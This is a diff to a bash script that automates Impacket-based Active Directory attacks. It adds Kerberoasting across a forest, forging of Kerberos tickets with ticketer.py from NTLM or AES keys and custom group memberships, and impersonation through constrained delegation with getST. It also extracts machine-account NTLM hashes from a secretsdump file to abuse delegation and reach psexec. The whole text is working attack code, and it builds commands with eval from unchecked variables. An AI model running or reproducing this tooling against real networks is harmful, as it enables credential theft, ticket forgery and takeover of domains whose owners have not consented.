@@ -285,10 +285,23 @@ run_impacket_asrep_roasting() {
     run_impacket "impacket-GetNPUsers" "-request $1"
 }
 
+run_impacket_kerberoast_forest() {
+    if [[ -z "$target_domain" ]]; then
+        echo "Target domain must be set before running Impacket Kerberoast for forest."
+        return 1
+    fi
+    local impacket_additional_options="-target-domain $target_domain"
+    run_impacket_kerberoast "$1"
+}
+
 run_impacket_kerberoast() {
     if [[ -z "$hash_file" ]]; then
-        hash_file="hashes.kerberoast"
-    fi
+        if [[ -z $domain ]]; then
+            hash_file="hashes.kerberoast"
+        else
+            hash_file="hashes.kerberoast.$domain"
+        fi
+    fi    
     if [[ -z $dc_ip ]]; then
         echo "Warning, DC IP is not set"
     fi
@@ -299,8 +312,8 @@ run_impacket_kerberoast() {
 
 run_impacket_getspns() {
     echo "Running Impacket GetUserSPNs..."
-    hash_file=""
-    target_ip=""
+    local hash_file
+    local target_ip
     run_impacket "impacket-GetUserSPNs"
 }
 
@@ -335,27 +348,39 @@ run_impacket_ticketer() {
         echo "Ticket target_username must be set before running ticketer."
         return 1
     fi
-    local domain_information=$(run_impacket_lookupsid)
+    echo "Ensure that your target_ip points to the domain controller"
+    run_impacket_lookupsid | tee lookupsid_$target_ip.txt
+    local domain_information=$(cat lookupsid_$target_ip.txt)
     local domain_sid=$(echo "$domain_information" | grep "Domain SID" | awk -F': ' '{print $2}' )
     if [[ -z $domain_sid ]]; then
         echo "Failed to extract Domain SID from LookUpSID output."
         return 1
     fi
     echo "Domain SID: $domain_sid"
-    local target_user_sid=$(echo "$domain_information" | grep "$target_username" | awk -F ':' '{print $1}')   
     if [[ -z $target_user_sid ]]; then
-        echo "Failed to extract User SID for $target_username from LookUpSID output."
-        return 1
+        local target_user_sid=$(echo "$domain_information" | grep "$target_username" | awk -F ':' '{print $1}')   
+        if [[ -z $target_user_sid ]]; then
+            echo "Failed to extract User SID for $target_username from LookUpSID output."
+            return 1
+        fi
     fi
     echo "User SID: $target_user_sid"
     local ticket_hash_option=""
     if [[ -z $ntlm_hash ]] && [[ -z $aes_key ]]; then
         if [[ ! -z $password ]]; then
-            ntlm_hash=$(generate_ntlm_hash "$password")
+            if [[ -z $ticket_key_option ]] || [[ $ticket_key_option == "rc4" ]]; then
+                ntlm_hash=$(generate_ntlm_hash "$password")
+            elif [[ $ticket_key_option == "aes" ]]; then
+                aes_key=$(generate_aes_kerberos_key "$password" | grep "AES256" | awk -F': ' '{print $2}')
+            else
+                echo "Unsupported key option: $ticket_key_option"
+                return 1
+            fi
         fi
     fi    
     if [[ ! -z $ntlm_hash ]]; then
         ticket_hash_option+="-nthash $ntlm_hash "
+        target_nthash=$ntlm_hash
     fi
     if [[ ! -z $aes_key ]]; then
         ticket_hash_option+="-aesKey $aes_key "
@@ -364,15 +389,29 @@ run_impacket_ticketer() {
     #if [[ ! -z $username ]] && [[ ! -z $password ]]; then
     #    ticket_authentication_option+="-request -user $username -password '$password' "
     #fi
+    # Netbios domain name, so remove the domain suffix if present
+    if [[ $domain == *"."* ]]; then
+        domain=$(echo "$domain" | awk -F'.' '{print $1}')
+    fi
     if [[ -f "$target_username.ccache" ]]; then
         rm "$target_username.ccache"
     fi
-    local ticketer_command="ticketer.py -domain-sid $domain_sid -user-id $target_user_sid -domain $domain $ticket_hash_option $ticket_authentication_option $ticket_additional_option \"$target_username\""
+    local ticket_additional_option_local=$ticket_additional_option
+    if [[ ! -z $target_groups ]]; then  
+        ticket_additional_option_local+=" -groups $target_groups"
+    fi
+    local ticketer_command="ticketer.py -domain-sid $domain_sid -user-id $target_user_sid -domain $domain $ticket_hash_option $ticket_authentication_option $ticket_additional_option_local \"$target_username\""
     echo $ticketer_command
     eval $ticketer_command
     if [[ -f "$target_username.ccache" ]]; then
         echo "Ticket successfully created: $target_username.ccache"
         KRB5CCNAME="$target_username.ccache"
+        if [[ ! -z $target_nthash ]]; then
+            impacket-describeTicket $KRB5CCNAME --rc4 $target_nthash
+        elif [[ ! -z $aes_key ]]; then
+            impacket-describeTicket $KRB5CCNAME --aes $aes_key
+        fi
+        target_ip=$(echo "$target_spn" | awk -F'/' '{print $2}')
     fi
 
 }
@@ -523,9 +562,13 @@ perform_generic_ticket () {
         echo "Admin ccache = $admin_ccache"
     fi
     KRB5CCNAME="$admin_ccache"
+    impacket-describeTicket $KRB5CCNAME --rc4 $target_nthash
     username="$target_username_local"
     domain=$target_domain_fqdn
     target_ip=$target_dc
+    if [[ $target_dc != *"."* ]]; then
+        target_ip="$target_dc.$target_domain_fqdn"
+    fi
     run_impacket_psexec ""
 
 
@@ -572,9 +615,9 @@ run_impacket_getST() {
     fi        
     local domain="$domain_fqdn"
     target_ip=""
-    run_impacket "impacket-getST" "-spn $target_spn -impersonate $target_impersonate_username"
-    local st_ccache="$target_impersonate_username@$target_spn@${domain_fqdn^^}.ccache"
-    st_ccache=$(echo "$st_ccache" | sed -E 's/\//_/g')
+    local getst_logfile="getst.$domain_fqdn.log"
+    run_impacket "impacket-getST" "-spn $target_spn -impersonate $target_impersonate_username" | tee "$getst_logfile"
+    local st_ccache=$(cat "$getst_logfile" | grep -oP "Saving ticket in \K.*")
     if [[ -f "$st_ccache" ]]; then
         echo "ST ccache obtained: $st_ccache"
         KRB5CCNAME="$st_ccache"
@@ -602,4 +645,48 @@ run_impacket_constrained_delegation() {
     local ntlm_hash=$kcd_ntlm_hash
     run_impacket_getTGT
     run_impacket_getST    
+}
+
+
+perform_allowedToDelegate() {
+    echo "Performing allowed to delegate check"
+    if [[ ! -z $domain_fqdn ]]; then
+        if [[ -z $domain ]]; then
+            local domain="$domain_fqdn"
+        fi
+    fi
+    if [[ -z $target_ip ]]; then
+        if [[ ! -z $domain_fqdn ]]; then
+            target_ip=$domain_fqdn
+        elif [[ ! -z $domain ]]; then
+            target_ip=$domain        
+        else
+            echo "Failed to determine target IP."
+            return 1        
+        fi
+    fi
+    echo "Target IP: $target_ip"
+    if [[ -z $secretsdump_file ]]; then
+        echo "Secretsdump file must be provided."
+        return 1
+    fi
+    if [[ -z $controlled_machine ]]; then
+        echo "Controlled machine must be provided."
+        return 1
+    fi 
+    local username="${controlled_machine%\$}\$"
+    echo "Using username: $username"
+    local test_user="${username%\$}"
+    local ntlm_hash=$(cat "$secretsdump_file" | grep "$test_user" | tail -n 1 | awk -F ':' '{print $3}')
+    echo "NTLM hash for $test_user: $ntlm_hash"
+    local command="findDelegation.py -hashes :$ntlm_hash '$domain/$username'  -user '$username'"
+    echo "Running command: $command"
+    eval "$command"
+    local username="${controlled_machine%\$}\$"
+    local impacket_additional_options
+    if [[ $target_spn != *"cifs" ]] ; then
+        impacket_additional_options="-altservice 'cifs'"
+    fi
+    run_impacket_getST
+        
 }
